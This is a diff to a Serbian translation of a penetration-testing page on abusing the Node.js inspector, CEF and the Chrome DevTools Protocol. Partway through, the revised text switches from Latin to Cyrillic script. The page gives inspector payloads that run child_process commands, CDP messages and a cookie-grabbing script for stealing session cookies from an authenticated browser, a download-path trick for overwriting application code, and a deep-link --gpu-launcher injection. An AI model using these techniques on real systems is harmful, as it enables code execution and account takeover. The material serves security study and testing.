@@ -1,19 +1,19 @@
-# Zloupotreba Node inspector/CEF debug-a
+# <span class="translation-source-anchor" id="node-inspectorcef-debug-abuse"></span>Zloupotreba Node inspektora/CEF debagera
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Istorijski praktični primeri uključuju Multimaster walkthrough i CVE-2019-1414 napad preko Visual Studio Code debugger-a; koristite ih kao kontekst specifičan za određenu verziju, umesto da pretpostavite da svaki aktuelni Electron ili Chromium cilj izlaže iste primitive.<sup>[[1]](#references)[[3]](#references)</sup>
+Istorijski praktični primeri uključuju vodič za Multimaster i napad na debager Visual Studio Code-a CVE-2019-1414; posmatrajte ih kao kontekst specifičan za određenu verziju, umesto da pretpostavljate da svaki aktuelni cilj Electron ili Chromium izlaže iste primitive.<sup>[[1]](#references)[[3]](#references)</sup>
 
-## Osnovne informacije
+## <span class="translation-source-anchor" id="basic-information"></span>Osnovne informacije
 
-[Iz dokumentacije](https://nodejs.org/learn/getting-started/debugging): Kada se pokrene uz prekidač `--inspect`, Node.js proces osluškuje zahteve debugging klijenta. **Podrazumevano**, osluškuje na hostu i portu **`127.0.0.1:9229`**. Svakom procesu se dodeljuje i **jedinstven** **UUID**.<sup>[[4]](#references)</sup>
+[Iz dokumentacije](https://nodejs.org/learn/getting-started/debugging): Kada se pokrene pomoću prekidača `--inspect`, Node.js proces osluškuje zahteve klijenta za otklanjanje grešaka. Pod **razumevanim** podešavanjima, osluškivaće na hostu i portu **`127.0.0.1:9229`**. Svakom procesu se takođe dodeljuje **jedinstveni** **UUID**.<sup>[[4]](#references)</sup>
 
-Inspector klijenti moraju da znaju i navedu adresu hosta, port i UUID da bi se povezali. Puna URL adresa izgledaće otprilike ovako: `ws://127.0.0.1:9229/0f2c936f-b1cd-4ac9-aab3-f63b0f33d55e`.<sup>[[4]](#references)</sup>
+Klijenti inspektora moraju znati i navesti adresu hosta, port i UUID da bi se povezali. Puna URL adresa izgledaće otprilike ovako: `ws://127.0.0.1:9229/0f2c936f-b1cd-4ac9-aab3-f63b0f33d55e`.<sup>[[4]](#references)</sup>
 
 > [!WARNING]
-> Pošto **debugger ima pun pristup Node.js izvršnom okruženju**, zlonamerni akter koji može da se poveže na ovaj port možda može da izvršava proizvoljan kod u ime Node.js procesa (**potencijalna eskalacija privilegija**).<sup>[[4]](#references)</sup>
+> Pošto **debager ima pun pristup Node.js okruženju za izvršavanje**, zlonamerni akter koji može da se poveže na ovaj port možda će moći da izvršava proizvoljan kod u ime Node.js procesa (**potencijalno podizanje privilegija**).<sup>[[4]](#references)</sup>
 
-Inspector se može pokrenuti na nekoliko načina:<sup>[[4]](#references)</sup>
+Postoji nekoliko načina za pokretanje inspektora:<sup>[[4]](#references)</sup>
 
 ```bash
 node --inspect app.js #Will run the inspector in port 9229
@@ -26,24 +26,24 @@ node --inspect --inspect-port=0 app.js #Will run the inspector in a random port
 # Note that using "--inspect-port" without "--inspect" or "--inspect-brk" won't run the inspector
 ```
 
-Kada pokrenete proces koji se ispituje, pojaviće se nešto poput ovoga:<sup>[[4]](#references)</sup>
+Kada pokrenete proces koji se nadzire, pojaviće se nešto poput ovoga:<sup>[[4]](#references)</sup>
 
 ```
 Debugger ending on ws://127.0.0.1:9229/45ea962a-29dd-4cdd-be08-a6827840553d
 For help, see: https://nodejs.org/en/docs/inspector
 ```
 
-Procesi zasnovani na **CEF** (**Chromium Embedded Framework**) mogu da izlože debugger pomoću opcije `--remote-debugging-port=9222`. Ovo izlaže browser preko [**Chrome DevTools Protocol**](https://chromedevtools.github.io/devtools-protocol/), a ne Node.js inspector-a, pa payloads zasnovani na Node.js `process` nisu podrazumevano direktno primenljivi.<sup>[[2]](#references)[[5]](#references)</sup>
+Procesi zasnovani na **CEF-u** (**Chromium Embedded Framework-u**) mogu da izlože debager pomoću opcije `--remote-debugging-port=9222`. Time se pregledač izlaže preko [**Chrome DevTools protokola**](https://chromedevtools.github.io/devtools-protocol/), a ne preko Node.js inspektora, tako da korisni tereti zasnovani na Node.js `process` objektu nisu direktno primenljivi po podrazumevanim podešavanjima.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Kada pokrenete browser sa uključenim debuggerom, pojaviće se nešto poput ovoga:<sup>[[2]](#references)[[5]](#references)</sup>
+Kada pokrenete pregledač u režimu otklanjanja grešaka, pojaviće se nešto poput ovoga:<sup>[[2]](#references)[[5]](#references)</sup>
 
 ```
 DevTools listening on ws://127.0.0.1:9222/devtools/browser/7d7aa9d9-7c61-4114-b4c6-fcf5c35b4369
 ```
 
-### Enumerisanje i upravljanje CDP endpointom
+### <span class="translation-source-anchor" id="enumerating-and-driving-a-cdp-endpoint"></span>Enumerisanje CDP krajnje tačke i upravljanje njome
 
-HTTP discovery endpointi razlikuju **browser** WebSocket od pojedinačnih **target** WebSocketova (tab, worker, extension itd.). Pošaljite upit na `/json/version` za browser endpoint, a na `/json/list` za targete; vraćene vrednosti `webSocketDebuggerUrl` zatim se mogu direktno koristiti za upravljanje pomoću CDP poruka nalik JSON-RPC-u.<sup>[[5]](#references)</sup>
+HTTP krajnje tačke za otkrivanje razlikuju WebSocket za **pregledač** od WebSocket-ova za pojedinačne **ciljeve** (karticu, radnik, ekstenziju itd.). Zatražite `/json/version` za krajnju tačku pregledača, a `/json/list` za ciljeve; zatim se vraćene vrednosti `webSocketDebuggerUrl` mogu direktno koristiti za upravljanje pomoću poruka nalik JSON-RPC-u iz CDP-a.<sup>[[5]](#references)</sup>
 
 ```bash
 # Browser metadata and browser-level WebSocket
@@ -57,7 +57,7 @@ BROWSER_WS=$(curl -s http://127.0.0.1:9222/json/version | jq -r .webSocketDebugg
 PAGE_WS=$(curl -s http://127.0.0.1:9222/json/list | jq -r '[.[] | select(.type=="page")][0].webSocketDebuggerUrl')
 ```
 
-Na primer, povežite se pomoću `websocat "$BROWSER_WS"` i pošaljite `{"id":1,"method":"Target.getTargets"}` ili `{"id":2,"method":"Storage.getCookies"}`. Na page target-u (`websocat "$PAGE_WS"`), `Runtime.evaluate` se izvršava u tom renderer-u, a `Page.captureScreenshot` vraća screenshot kodiran u base64 formatu. `document.cookie` ne može da otkrije `HttpOnly` kolačiće, dok `Storage.getCookies` traži kolačiće iz browser-ovog skladišta.<sup>[[5]](#references)</sup>
+Na primer, povežite se pomoću `websocat "$BROWSER_WS"` i pošaljite `{"id":1,"method":"Target.getTargets"}` ili `{"id":2,"method":"Storage.getCookies"}`. Na cilju stranice (`websocat "$PAGE_WS"`), `Runtime.evaluate` se izvršava u tom rendereru, a `Page.captureScreenshot` vraća snimak ekrana kodiran u base64 formatu. `document.cookie` ne može da otkrije kolačiće `HttpOnly`, dok `Storage.getCookies` traži od pregledača pristup skladištu kolačića.<sup>[[5]](#references)</sup>
 
 ```json
 {"id":3,"method":"Runtime.evaluate","params":{"expression":"({url:location.href,title:document.title,cookie:document.cookie})","returnByValue":true}}
@@ -66,14 +66,14 @@ Na primer, povežite se pomoću `websocat "$BROWSER_WS"` i pošaljite `{"id":1,"
 
 ### Pregledači, WebSocket-i i politika istog porekla <a href="#browsers-websockets-and-same-origin-policy" id="browsers-websockets-and-same-origin-policy"></a>
 
-Veb-sajtovi otvoreni u veb-pregledaču mogu da šalju WebSocket i HTTP zahteve u skladu sa bezbednosnim modelom pregledača. **Početna HTTP veza** je neophodna da bi se **dobio jedinstveni ID sesije debugger-a**. **Politika istog porekla** sprečava veb-sajtove da uspostave **ovu HTTP vezu**. Kao dodatnu zaštitu od [**DNS rebinding napada**](https://en.wikipedia.org/wiki/DNS_rebinding)**,** Node.js proverava da li zaglavlja **'Host'** za tu vezu navode **IP adresu** ili tačno **`localhost`**.<sup>[[4]](#references)</sup>
+Veb-sajtovi otvoreni u veb-pregledaču mogu da šalju WebSocket i HTTP zahteve u skladu sa bezbednosnim modelom pregledača. Neophodna je **početna HTTP veza** da bi se **dobio jedinstveni ID sesije debagera**. **Politika istog porekla** **sprečava** veb-sajtove da uspostave **ovu HTTP vezu**. Radi dodatne zaštite od [**napada DNS ponovnim povezivanjem**](https://en.wikipedia.org/wiki/DNS_rebinding), Node.js proverava da li zaglavlja **„Host“** za vezu precizno navode ili **IP adresu** ili **`localhost`** .<sup>[[4]](#references)</sup>
 
 > [!TIP]
-> Ove **bezbednosne mere sprečavaju iskorišćavanje inspector-a** za pokretanje koda **samim slanjem HTTP zahteva** (što bi se moglo uraditi iskorišćavanjem ranjivosti SSRF).<sup>[[4]](#references)</sup>
+> Ove **bezbednosne mere sprečavaju iskorišćavanje inspektora** za pokretanje koda **samo slanjem HTTP zahteva** (što bi se moglo uraditi iskorišćavanjem ranjivosti SSRF).<sup>[[4]](#references)</sup>
 
-### Pokretanje inspector-a u aktivnim procesima
+### <span class="translation-source-anchor" id="starting-inspector-in-running-processes"></span>Pokretanje inspektora u aktivnim procesima
 
-Možete poslati **signal SIGUSR1** pokrenutom Node.js procesu da biste pokrenuli **inspector** na podrazumevanom portu. Međutim, imajte na umu da su vam potrebne dovoljne privilegije. Zato vam ovo može omogućiti **privilegovan pristup informacijama unutar procesa**, ali ne i direktnu eskalaciju privilegija.<sup>[[4]](#references)</sup>
+Možete poslati **signal SIGUSR1** aktivnom Node.js procesu kako biste pokrenuli **inspektor** na podrazumevanom portu. Međutim, imajte na umu da morate imati dovoljne privilegije, pa vam to može omogućiti **privilegovan pristup informacijama unutar procesa** , ali ne i direktno podizanje privilegija.<sup>[[4]](#references)</sup>
 
 ```bash
 kill -s SIGUSR1 <nodejs-ps>
@@ -81,15 +81,15 @@ kill -s SIGUSR1 <nodejs-ps>
 ```
 
 > [!TIP]
-> Ovo je korisno u kontejnerima jer **gašenje procesa i pokretanje novog** sa opcijom `--inspect` **nije moguće** zato što će **kontejner** biti **ugašen** zajedno sa procesom.<sup>[[6]](#references)</sup>
+> Ovo je korisno u kontejnerima jer **gašenje procesa i pokretanje novog** sa opcijom `--inspect` **nije moguće** jer će **kontejner** biti **ugašen** zajedno sa procesom.<sup>[[6]](#references)</sup>
 
-### Povezivanje sa inspector/debugger-om
+### <span class="translation-source-anchor" id="connect-to-inspectordebugger"></span>Povezivanje sa inspektorom/otklanjačem grešaka
 
-Da biste se povezali sa **pregledačem zasnovanim na Chromium-u**, možete pristupiti URL-ovima `chrome://inspect` ili `edge://inspect` za Chrome odnosno Edge. Klikom na dugme Configure treba proveriti da li su **ciljni host i port** ispravno navedeni. Slika prikazuje primer Remote Code Execution (RCE):<sup>[[2]](#references)[[4]](#references)</sup>
+Da biste se povezali sa **pregledačem zasnovanim na Chromiumu**, možete pristupiti URL adresama `chrome://inspect` ili `edge://inspect` za Chrome, odnosno Edge. Klikom na dugme Configure treba proveriti da li su **ciljni host i port** ispravno navedeni. Slika prikazuje primer daljinskog izvršavanja koda (RCE):<sup>[[2]](#references)[[4]](#references)</sup>
 
-![Nakon toga će se pojaviti URL za pristup debugger-u. npr. ws://127.0.0.1:9229/45ea962a-29dd-4cdd-be08-a6827840553d - Povezivanje sa inspector/debugger-om: Da biste se povezali sa pregledačem zasnovanim na Chromium-u,...](<../../images/image (674).png>)
+![Nakon toga će se pojaviti URL za pristup programu za otklanjanje grešaka, npr. ws://127.0.0.1:9229/45ea962a-29dd-4cdd-be08-a6827840553d - Povezivanje sa inspektorom/otklanjačem grešaka: Da biste se povezali sa pregledačem zasnovanim na Chromiumu,...](<../../images/image (674).png>)
 
-Pomoću **komandne linije** možete se povezati sa debugger/inspector-om koristeći:<sup>[[2]](#references)[[4]](#references)</sup>
+Pomoću **komandne linije** možete se povezati sa otklanjačem grešaka/inspektorom pomoću:<sup>[[2]](#references)[[4]](#references)</sup>
 
 ```bash
 node inspect <ip>:<port>
@@ -98,7 +98,7 @@ node inspect 127.0.0.1:9229
 debug> exec("process.mainModule.require('child_process').exec('/Applications/iTerm.app/Contents/MacOS/iTerm2')")
 ```
 
-Alat [**https://github.com/taviso/cefdebug**](https://github.com/taviso/cefdebug) omogućava da **pronađe inspektore** koji rade lokalno i **ubrizga kod** u njih.<sup>[[2]](#references)</sup>
+Alat [**https://github.com/taviso/cefdebug**](https://github.com/taviso/cefdebug) omogućava da **pronađete inspektore** koji rade lokalno i da u njih **ubacite kod**.<sup>[[2]](#references)</sup>
 
 ```bash
 #List possible vulnerable sockets
@@ -110,14 +110,14 @@ Alat [**https://github.com/taviso/cefdebug**](https://github.com/taviso/cefdebug
 ```
 
 > [!TIP]
-> Imajte na umu da **NodeJS RCE exploit-i neće raditi** ako ste povezani sa pregledačem preko [**Chrome DevTools Protocol**](https://chromedevtools.github.io/devtools-protocol/) (potrebno je da proverite API kako biste pronašli zanimljive stvari koje možete da uradite pomoću njega).<sup>[[2]](#references)[[5]](#references)</sup>
+> Imajte na umu da **RCE eksploiti za NodeJS neće raditi** ako ste povezani sa pregledačem putem [**Chrome DevTools Protocol**](https://chromedevtools.github.io/devtools-protocol/) (potrebno je da pregledate API i pronađete zanimljive stvari koje možete da uradite pomoću njega).<sup>[[2]](#references)[[5]](#references)</sup>
 
-## RCE u NodeJS Debugger/Inspector-u
+## <span class="translation-source-anchor" id="rce-in-nodejs-debuggerinspector"></span>RCE u NodeJS Debuggeru/Inspectoru
 
 > [!TIP]
-> Ako ste došli ovde tražeći kako da dobijete [**RCE putem XSS-a u Electron-u, pogledajte ovu stranicu.**](../../desktop-application-security/electron-desktop-apps/index.html)
+> Ako ste došli ovde tražeći kako da ostvarite [**RCE putem XSS-a u Electronu, pogledajte ovu stranicu.**](../../desktop-application-security/electron-desktop-apps/index.html)
 
-Neki uobičajeni načini za dobijanje **RCE-a** kada možete da se **povežete** sa Node **inspector-om** koriste nešto poput sledećeg (čini se da ovo **neće raditi u vezi sa Chrome DevTools protocol-om**):<sup>[[2]](#references)</sup>
+Neki uobičajeni načini za postizanje **RCE-a** kada možete da se **povežete** sa Node **inspektorom** uključuju korišćenje nečega poput ovoga (izgleda da ovo **neće raditi pri povezivanju putem Chrome DevTools protokola**):<sup>[[2]](#references)</sup>
 
 ```javascript
 process.mainModule.require("child_process").exec("calc")
@@ -126,39 +126,39 @@ require("child_process").spawnSync("calc.exe")
 Browser.open(JSON.stringify({ url: "c:\\windows\\system32\\calc.exe" }))
 ```
 
-## Payload-i Chrome DevTools protokola
+## <span class="translation-source-anchor" id="chrome-devtools-protocol-payloads"></span>Sadržaji za Chrome DevTools Protocol
 
-API možete da proverite ovde: [https://chromedevtools.github.io/devtools-protocol/](https://chromedevtools.github.io/devtools-protocol/).<sup>[[5]](#references)</sup>
-U ovom odeljku ću samo navesti zanimljive stvari za koje sam pronašao da su ih ljudi koristili za zloupotrebu ovog protokola.
+API možete pogledati ovde: [https://chromedevtools.github.io/devtools-protocol/](https://chromedevtools.github.io/devtools-protocol/).<sup>[[5]](#references)</sup>
+U ovom odeljku ću samo navesti zanimljive stvari za koje sam pronašao da su ih ljudi koristili za iskorišćavanje ovog protokola.
 
-### Ograničenje podrazumevanog profila u Chrome 136+
+### <span class="translation-source-anchor" id="chrome-136-default-profile-restriction"></span>Ograničenje podrazumevanog profila u Chromeu 136+
 
-Počev od **Chrome 136**, Chrome ignoriše opcije `--remote-debugging-port` i `--remote-debugging-pipe` kada ciljaju **podrazumevani direktorijum sa podacima Chrome-a**. Opcija mora da se koristi zajedno sa nestandardnom opcijom `--user-data-dir`, čiji zaseban ključ za šifrovanje i izolovano stanje pregledača sprečavaju jednostavnu tehniku zasnovanu na zastavicama da izloži uobičajeni, autentifikovani profil korisnika. Ne treba pretpostaviti da ovo ograničenje specifično za Chrome važi za starije verzije Chrome-a, Chrome for Testing, aplikacije Electron/CEF ili druge izvedenice Chromium-a bez prethodne provere.<sup>[[14]](#references)</sup>
+Počevši od **Chromea 136**, Chrome ignoriše opcije `--remote-debugging-port` i `--remote-debugging-pipe` kada se koriste sa **podrazumevanim direktorijumom Chrome podataka**. Ova opcija mora da se koristi uz nestandardni `--user-data-dir`, čiji zaseban ključ za šifrovanje i izolovano stanje pregledača sprečavaju da jednostavna tehnika zasnovana na zastavicama izloži uobičajeni profil korisnika sa aktivnim sesijama. Ne treba pretpostavljati da se ovo ograničenje, specifično za Chrome, odnosi i na starije verzije Chromea, Chrome for Testing, aplikacije Electron/CEF ili druge izvedenice Chromiuma bez prethodne provere.<sup>[[14]](#references)</sup>
 
 ```bash
 # Valid current-Chrome debugging setup, but this is a new isolated profile
 google-chrome --remote-debugging-port=9222 --user-data-dir=/tmp/chrome-cdp-lab
 ```
 
-Prema tome, to što vidite trenutni Chrome proces pokrenut samo sa opcijom `--remote-debugging-port` **ne** dokazuje da je CDP postao aktivan. Proverite listener i `/json/version`, pa utvrdite koji profil ga zaista koristi.<sup>[[14]](#references)</sup>
+Дакле, то што је покренут Chrome процес са параметром `--remote-debugging-port`, само по себи **не** доказује да је CDP постао активан. Проверите да ли слушалац ради и проверите `/json/version`, па утврдите који профил га заправо подржава.<sup>[[14]](#references)</sup>
 
-### Ubrizgavanje parametara putem deep linkova
+### <span class="translation-source-anchor" id="parameter-injection-via-deep-links"></span>Убризгавање параметара путем дубинских веза
 
-U slučaju [**CVE-2021-38112**](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/), Rhino Security je otkrio da je aplikacija zasnovana na CEF-u u sistemu registrovala prilagođeni UR**I** (workspaces://index.html), koji je primao ceo URI, a zatim pokretao aplikaci**ju** zasnovanu na CEF-u sa konfiguracijom koja se delimično sastavljala na osnovu tog URI-ja.<sup>[[8]](#references)</sup>
+У [**CVE-2021-38112**](https://rhinosecuritylabs.com/aws/cve-2021-38112-aws-workspaces-rce/), Rhino Security је открио да је апликација заснована на CEF-у **регистровала прилагођени UR**I у систему (workspaces://index.html) који је примао целу URI адресу, а затим **покретао апликацију засновану на CEF-у** са конфигурацијом делимично формираном на основу те URI адресе.<sup>[[8]](#references)</sup>
 
-Otkriveno je da su URI parametri dekodirani iz URL-a i korišćeni za pokretanje osnovne CEF aplikacije, što je korisniku omogućavalo da **ubaci** zastavicu **`--gpu-launcher`** u **komandnu liniju** i izvrši proizvoljne komande.<sup>[[8]](#references)</sup>
+Откривено је да су параметри URI адресе декодирани из URL формата и коришћени за покретање основне CEF апликације, што је кориснику омогућавало да **убаци** заставицу **`--gpu-launcher`** у **командну линију** и изврши произвољне радње.<sup>[[8]](#references)</sup>
 
-Dakle, payload poput ovog:
+Дакле, корисни терет попут овог:
 
 ```
 workspaces://anything%20--gpu-launcher=%22calc.exe%22@REGISTRATION_CODE
 ```
 
-Pokrenuće calc.exe.<sup>[[8]](#references)</sup>
+Покренуће calc.exe.<sup>[[8]](#references)</sup>
 
-### Prepisivanje datoteka
+### <span class="translation-source-anchor" id="overwrite-files"></span>Преписивање датотека
 
-Promenite fasciklu u koju će se **preuzete datoteke čuvati** i preuzmite datoteku da biste **prepisali** često korišćeni **izvorni kod** aplikacije svojim **zlonamernim kodom**.<sup>[[5]](#references)[[6]](#references)</sup>
+Промените фасциклу у коју ће се **сачувати преузете датотеке** , па преузмите датотеку којом ћете **преписати** често коришћени **изворни код** апликације својим **злонамерним кодом**.<sup>[[5]](#references)[[6]](#references)</sup>
 
 ```javascript
 ws = new WebSocket(url) //URL of the chrome devtools service
@@ -174,21 +174,21 @@ ws.send(
 )
 ```
 
-### Webdriver RCE i eksfiltracija
+### <span class="translation-source-anchor" id="webdriver-rce-and-exfiltration"></span>RCE и ексфилтрација путем WebDriver-а
 
-STAR Labs je pokazao da izloženi WebDriver/CDP servisi mogu omogućiti proizvoljno čitanje datoteka i RCE; DNS rebinding u nekim konfiguracijama može dovršiti lanac eksploatacije.<sup>[[9]](#references)</sup>
+STAR Labs је показао да изложене услуге WebDriver/CDP могу омогућити произвољно читање датотека и RCE; у неким конфигурацијама, DNS rebinding може довршити ланац експлоатације.<sup>[[9]](#references)</sup>
 
-ChromeDriver-ov WebDriver servis se razlikuje od Chrome DevTools/CDP-a. Njegova [`goog:chromeOptions.binary` capability](https://developer.chrome.com/docs/chromedriver/capabilities) opcija određuje izvršnu datoteku pregledača koja se pokreće za novu sesiju. Ako neprivilegovani pozivalac može da pristupi ChromeDriver servisu koji radi kao root i pošalje sesiju sa putanjom do izvršne datoteke koju kontroliše, to pokretanje može preći granicu privilegija servisa. Prazan odgovor na `/sessions` ne određuje da li je moguće kreirati nove sesije. Pre nego što zaključite da je ovaj pristup iskoristiv, proverite vlasnika procesa, stvarnu dostupnost listener-a, autorizaciju sesije, pristup izvršnoj datoteci i mere ograničavanja; samo ime procesa ili uobičajeni port nisu dovoljni. [Google-ove bezbednosne smernice](https://developer.chrome.com/docs/chromedriver/security-considerations) preporučuju pokretanje ChromeDriver-a pod neprivilegovanim nalogom. Pasivno nabrajanje ne bi trebalo da kreira WebDriver sesiju.
+WebDriver услуга ChromeDriver-а разликује се од Chrome DevTools-а/CDP-а. Његова могућност [`goog:chromeOptions.binary`](https://developer.chrome.com/docs/chromedriver/capabilities) бира извршну датотеку прегледача која се покреће за нову сесију. Ако непривилеговани позивалац може да приступи услузи ChromeDriver-а која ради као root и да захтева сесију уз путању до извршне датотеке коју сам контролише, то покретање може прећи границу привилегија услуге. Празан одговор `/sessions` не утврђује да ли је могуће креирати нове сесије. Пре него што закључите да је овај пут употребљив, проверите власника процеса, стварну доступност слушаоца, овлашћења за сесије, приступ извршној датотеци и мере ограничења; само име процеса или уобичајени порт нису довољни. [Google-ове безбедносне смернице](https://developer.chrome.com/docs/chromedriver/security-considerations) препоручују покретање ChromeDriver-а под непривилегованим налогом. Пасивно пописивање не би требало да креира WebDriver сесију.
 
-Za dodatne istorijske slučajeve bezbednosti automatizacije pregledača i Chromium-a pogledajte Counter WebDriver write-up i Project Zero probleme 773, 1742 i 1944.<sup>[[10]](#references)[[11]](#references)[[12]](#references)[[13]](#references)</sup>
+За додатне историјске случајеве везане за аутоматизацију прегледача и безбедност Chromium-а, погледајте извештај Counter WebDriver и проблеме Project Zero-а 773, 1742 и 1944.<sup>[[10]](#references)[[11]](#references)[[12]](#references)[[13]](#references)</sup>
 
-### Omogućavanje CDP-a unutar aktivnog Chromium procesa
+### <span class="translation-source-anchor" id="enabling-cdp-inside-a-live-chromium-process"></span>Омогућавање CDP-а у покренутом Chromium процесу
 
-Chrome-ovo ograničenje podrazumevanog profila blokira samo put aktivacije preko komandne linije. Uz dovoljan pristup istog korisnika za manipulisanje procesom pregledača, originalni [**CDP-Enabler**](https://github.com/deathflamingo/CDP-Enabler) i Cobalt Strike [**CDP-Enable-BOF**](https://github.com/kingofthenops/CDP-Enable-BOF) pozivaju Chromium-ovu neizvezenu funkciju `content::DevToolsAgentHost::StartRemoteDebuggingServer` unutar već pokrenutog `chrome.exe` ili `msedge.exe`. Zbog toga krajnja tačka pripada stvarnom profilu i zadržava njegove kartice, ekstenzije, kolačiće i autentifikovano stanje.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
+Ограничење Chrome-а за подразумевани профил блокира само начин активирања преко командне линије. Уз довољан приступ процесу прегледача под истим корисником, оригинални [**CDP-Enabler**](https://github.com/deathflamingo/CDP-Enabler) и Cobalt Strike [**CDP-Enable-BOF**](https://github.com/kingofthenops/CDP-Enable-BOF) позивају Chromium-ову неизвезену функцију `content::DevToolsAgentHost::StartRemoteDebuggingServer` унутар већ покренутог `chrome.exe` или `msedge.exe`. Крајња тачка стога припада стварном профилу, задржавајући његове картице, проширења, колачиће и аутентификовано стање.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
 
-Za uobičajene x64 procese Chrome/Edge-a, BOF pronalazi prozor pregledača i učitani `chrome.dll`/`msedge.dll`, pretražuje udaljeni PE za maskirane potpise, alocira stub-ove i blok konteksta, privremeno zamenjuje proceduru prozora i izvršava završni poziv na **UI niti** pregledača. Relevantni ulazi tokom izvršavanja su `StartRemoteDebuggingServer`, Chromium-ov `operator new`, `TCPServerSocketFactory::CreateForHttpServer` i vtable fabrike. Izvršavanje se zaustavlja ako bilo koji obavezni potpis nema jedinstveno poklapanje.<sup>[[15]](#references)[[16]](#references)</sup>
+За уобичајене x64 Chrome/Edge процесе, BOF проналази прозор прегледача и учитани `chrome.dll`/`msedge.dll`, скенира удаљени PE за маскиране потписе, додељује стубове и блок контекста, привремено замењује процедуру прозора, и шаље завршни позив на **UI нит** прегледача. Релевантни улази за време извршавања су `StartRemoteDebuggingServer`, Chromium-ов `operator new`, `TCPServerSocketFactory::CreateForHttpServer` и фабрички vtable. Извршавање се прекида ако било који обавезни потпис нема јединствено поклапање.<sup>[[15]](#references)[[16]](#references)</sup>
 
-BOF prihvata režim pregledača i opciono port. Njegova pomoćna skripta zatim može da proveri krajnju tačku i prikupi kolačiće; `chrome-iso` je zaseban pristup za Windows granicu Chrome-ove izolacije procesa.<sup>[[16]](#references)</sup>
+BOF прихвата режим прегледача и опциони порт. Његова помоћна скрипта затим може да провери крајњу тачку и прикупи колачиће; `chrome-iso` је засебан пут за границу Windows изолације процеса у Chrome-у.<sup>[[16]](#references)</sup>
 
 ```text
 cdp-enable chrome
@@ -197,14 +197,14 @@ cdp-enable chrome-iso
 python .\grab_cookies.py --port 9222 --output cookies.json
 ```
 
-Putanja `chrome-iso` koristi samo handles ograničene na upite ka izolovanom procesu. Identifikuje instalirani `chrome.dll` čija se veličina PE slike podudara sa veličinom aktivnog procesa, razrešava simbole iz te lokalne slike i koristi Chromium-ov `WindowImpl` dispatch, zajedno sa sinhronim `WM_COPYDATA` i postojećim User32 hook-om iz slike, da bi pristupila UI thread-u.<sup>[[16]](#references)</sup>
+Пут `chrome-iso` користи само ручице са ограниченим упитима ка изолованом процесу. Проналази инсталирани `chrome.dll` чија се величина PE слике подудара са живим процесом, разрешава симболе из те локалне слике, и користи Chromium-ов `WindowImpl` диспечер уз синхрони `WM_COPYDATA` и постојећу User32 куку у слици да би приступио UI нити.<sup>[[16]](#references)</sup>
 
 > [!WARNING]
-> Ovo je tehnika za **manipulaciju browser procesom nakon kompromitacije**, a ne zaobilaženje autentifikacije preko mreže. Zavisi od verzije jer relevantni C++ simboli nisu izvezeni i mogu se promeniti nakon ažuriranja browser-a.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
+> Ово је техника **манипулације процесом прегледача након компромитовања** , а не заобилажење мрежне аутентификације. Зависи од верзије јер релевантни C++ симболи нису извезени и могу се променити након ажурирања прегледача.<sup>[[15]](#references)[[16]](#references)[[18]](#references)</sup>
 
-#### Osvežavanje potpisa nakon ažuriranja browser-a
+#### <span class="translation-source-anchor" id="refreshing-signatures-after-browser-updates"></span>Освежавање потписа након ажурирања прегледача
 
-Koristite tačnu verziju `chrome.dll` ili `msedge.dll` instaliranu na meti i odgovarajući PDB. `symchk.exe` iz Windows SDK-a preuzima simbole; zatim skripte iz repozitorijuma pronalaze `StartRemoteDebuggingServer`, izvode ulaze za allocator/socket-factory ili proveravaju svaki potpis ugrađen u BOF.<sup>[[16]](#references)[[18]](#references)</sup>
+Користите тачно ону верзију датотеке `chrome.dll` или `msedge.dll` која је инсталирана на циљу и одговарајући PDB. `symchk.exe` из Windows SDK-а преузима симболе; скрипте у репозиторијуму затим проналазе `StartRemoteDebuggingServer`, изводе улазе за алокатор/фабрику сокета или проверавају сваки потпис уграђен у BOF.<sup>[[16]](#references)[[18]](#references)</sup>
 
 ```powershell
 # Run from a directory containing the exact target DLL
@@ -216,13 +216,13 @@ python .\find_cdp_inputs.py .\chrome.dll 'C:\symbols\...\chrome.dll.pdb'
 python .\find_cdp_inputs.py .\chrome.dll --validate-bof-signatures
 ```
 
-Rezultat bez pogodaka ili sa više pogodaka ne sme se zameniti proizvoljnom adresom. Ako se poznati obrazac `operator new` ili `CreateForHttpServer` previše promenio da bi poslužio kao osnova za novu masku, upotrebite `pe_signature_finder.py` sa PDB-om da pregledate taj simbol i izvedete niz bajtova koji je jedinstven u ciljnom modulu.<sup>[[16]](#references)[[18]](#references)</sup>
+Резултат без погодака или са више погодака не сме се заменити произвољном адресом. Ако се познати образац `operator new` или `CreateForHttpServer` превише променио да би послужио за прављење нове маске, употребите `pe_signature_finder.py` са PDB-ом да прегледате тај симбол и изведете низ бајтова који је јединствен у циљном модулу.<sup>[[16]](#references)[[18]](#references)</sup>
 
-#### Ekstrakcija iz autentifikovanog pregledača pomoću CDP Toolkit-a
+#### <span class="translation-source-anchor" id="authenticated-browser-extraction-with-cdp-toolkit"></span>Извлачење података из аутентификованог прегледача помоћу CDP Toolkit-а
 
-Ova tehnika ne dešifruje App-Bound Encryption (ABE) offline niti uklanja vezivanje za uređaj. Umesto toga, koristi legitimni pregledač kao **oracle za dešifrovanje i proxy za autentifikovanu interakciju**: `Storage.getCookies` traži od aktivnog pregledača podatke iz njegovog skladišta kolačića, dok navigacija i screencast tokovi zadržavaju zahteve, skladište, autentifikaciju u preduzeću i ponašanje vezano za uređaj unutar postojećeg pregledača žrtve.<sup>[[17]](#references)[[18]](#references)</sup>
+Ова техника не дешифрује App-Bound Encryption (ABE) ван мреже нити уклања везивање за уређај. Уместо тога, легитимни прегледач третира као **оракул за дешифровање и посредник за аутентификовану интеракцију**: `Storage.getCookies` тражи од прегледача у раду његово складиште колачића, док токови рада за навигацију и пренос екрана задржавају захтеве, складиште, пословну аутентификацију и понашање везано за уређај унутар постојећег прегледача жртве.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Nakon prosleđivanja loopback CDP listener-a kroz pivot operatera, [**CDP Toolkit**](https://github.com/kingofthenops/CDP-toolkit) može da otkrije i prikupi uobičajene artefakte.<sup>[[17]](#references)[[18]](#references)</sup>
+Након прослеђивања CDP слушаоца на loopback адреси кроз операторов pivot, [**CDP Toolkit**](https://github.com/kingofthenops/CDP-toolkit) може да наброји и прикупи уобичајене артефакте.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```powershell
